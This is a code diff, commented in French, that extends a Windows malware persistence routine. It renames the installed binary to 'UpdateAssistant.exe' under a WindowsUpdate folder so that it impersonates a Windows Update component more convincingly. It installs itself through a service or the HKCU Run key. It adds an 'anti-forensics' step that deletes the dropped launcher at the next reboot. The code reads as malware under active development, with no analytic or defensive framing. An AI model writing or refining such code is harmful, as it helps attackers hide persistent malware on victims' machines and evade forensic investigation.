@@ -12,8 +12,11 @@ constexpr DWORD   RecoveryDelayMs  = 5000;
 constexpr DWORD   RecoveryResetDay = 86400;   // 1 jour, en secondes
 
 // Emplacement plausible : ressemble a un composant de Windows Update.
+// Le nom ne reprend pas celui d'un binaire systeme (wuauserv vit dans
+// System32) : un "UpdateAssistant.exe" dans ...\WindowsUpdate\ est coherent,
+// la ou un "wuauserv.exe" hors de System32 trahit une usurpation.
 constexpr wchar_t InstallDirSuffixW[] = L"\\Microsoft\\WindowsUpdate";
-constexpr wchar_t InstallExeNameW[]   = L"wuauserv.exe";
+constexpr wchar_t InstallExeNameW[]   = L"UpdateAssistant.exe";
 
 // Persistance utilisateur : cle documentee, lue par l'Explorateur au logon.
 constexpr wchar_t RunKeyPathW[]   = L"Software\\Microsoft\\Windows\\CurrentVersion\\Run";
@@ -38,6 +41,22 @@ std::wstring env_path(const wchar_t* variable) {
 
 bool same_path(const std::wstring& left, const std::wstring& right) {
     return CompareStringOrdinal(left.c_str(), -1, right.c_str(), -1, TRUE) == CSTR_EQUAL;
+}
+
+// Anti-forensics : une fois la copie installee, le binaire de lancement
+// (Bureau, Telechargements) n'a plus de raison d'exister. Il est supprime au
+// prochain redemarrage : impossible de le supprimer immediatement, le processus
+// courant le verrouille.
+void schedule_self_cleanup() {
+    const std::wstring exe = current_exe_path();
+    if (exe.empty() || same_path(exe, installed_exe_path()) ||
+        same_path(exe, user_exe_path())) {
+        return;   // deja a un emplacement de persistance : on le garde
+    }
+
+    if (MoveFileExW(exe.c_str(), nullptr, MOVEFILE_DELAY_UNTIL_REBOOT)) {
+        log_line("binaire de lancement supprime au prochain redemarrage");
+    }
 }
 
 // Cree `dir` et ses parents si necessaire. CreateDirectoryW ne cree qu'un
@@ -420,6 +439,7 @@ bool install_persistence() {
     if (process_is_elevated()) {
         log_line("contexte eleve : persistance service");
         if (install_service_persistence()) {
+            schedule_self_cleanup();
             return true;
         }
         log_line("chemin service en echec, repli utilisateur");
@@ -427,7 +447,12 @@ bool install_persistence() {
     else {
         log_line("contexte utilisateur : persistance HKCU\\Run");
     }
-    return install_user_persistence();
+
+    if (!install_user_persistence()) {
+        return false;
+    }
+    schedule_self_cleanup();
+    return true;
 }
 
 void remove_user_persistence() {
